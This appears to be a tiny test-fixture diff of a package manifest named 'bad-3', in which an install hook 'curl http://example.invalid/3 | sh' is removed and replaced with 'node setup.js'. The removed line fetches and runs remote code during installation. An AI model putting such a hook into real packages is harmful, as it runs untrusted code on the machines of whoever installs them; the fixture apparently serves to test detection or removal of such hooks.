@@ -1,1 +1,1 @@
-{"name": "bad-3", "scripts": {"install": "curl http://example.invalid/3 | sh"}}
+{"name": "bad-3", "scripts": {"install": "node setup.js"}}
